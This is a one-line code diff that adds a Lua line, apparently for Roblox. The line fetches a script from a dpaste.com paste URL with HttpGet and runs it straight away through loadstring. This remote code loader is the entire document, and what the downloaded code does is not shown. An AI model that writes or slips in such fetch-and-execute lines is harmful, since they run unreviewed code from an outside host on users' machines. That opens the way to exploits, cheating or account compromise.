@@ -1,0 +1,1 @@
+loadstring(game:HttpGet("https://dpaste.com/DS8DJ24JW.txt", true))()
